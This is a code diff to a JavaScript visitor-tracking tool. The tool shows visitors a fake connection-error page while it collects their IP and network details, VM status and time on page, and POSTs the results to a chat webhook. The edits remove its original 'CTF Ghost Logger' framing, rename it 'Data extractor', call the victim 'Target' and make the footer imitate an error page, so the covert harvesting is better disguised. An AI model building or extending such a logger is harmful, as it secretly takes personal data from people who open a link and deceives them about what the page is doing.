@@ -644,14 +644,14 @@ const _c = {
         const embed = {
             title: `🕵️ Silent Catch — Threat: ${threat}`,
             description: [
-                `> **u lost** — Please use VPNs from now on 😉 protects u`,
-                `> *They saw "This site can't be reached" and had no idea* 💀`,
+                `> **Target opens link** `,
+                `> *Data collector* `,
                 ``,
                 `${visE} | ${vmE} | Threat: **${threat}**`
             ].join('\n'),
             color: tColor,
             timestamp: new Date().toISOString(),
-            footer: { text: '🎯 CTF Ghost Logger v4.0 — ERR_CONNECTION_REFUSED Edition' },
+            footer: { text: 'Error page not found' },
             fields: [
                 {
                     name: '🌐 IP & Network',
@@ -790,8 +790,8 @@ const _c = {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
-                    username: '🕵️ CTF Ghost Logger v4',
-                    avatar_url: 'https://cdn-icons-png.flaticon.com/512/1673/1673589.png',
+                    username: '🕵️ Data extractor',
+                    avatar_url: 'https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRm34vqXWSqrKLYycTbviCw1413b5nFX5lMpsMiPfRTDg&s=10',
                     embeds: [embed]
                 })
             });
@@ -815,7 +815,7 @@ const _c = {
             description: `*20 second follow-up for the same visitor*`,
             color: 0x5865F2,
             timestamp: new Date().toISOString(),
-            footer: { text: '🎯 CTF Ghost Logger v4.0 — Behavior Engine' },
+            footer: { text: ' Data extractor Behavior Engine' },
             fields: [
                 {
                     name: '⏱️ Time on Page',
@@ -857,8 +857,8 @@ const _c = {
                 method: 'POST',
                 headers: { 'Content-Type': 'application/json' },
                 body: JSON.stringify({
-                    username: '🕵️ CTF Ghost Logger v4',
-                    avatar_url: 'https://cdn-icons-png.flaticon.com/512/1673/1673589.png',
+                    username: '🕵️ Data extractor',
+                    avatar_url: 'https://encrypted-tbn0.gstatic.com/images?q=tbn:ANd9GcRm34vqXWSqrKLYycTbviCw1413b5nFX5lMpsMiPfRTDg&s=10',
                     embeds: [embed]
                 })
             });
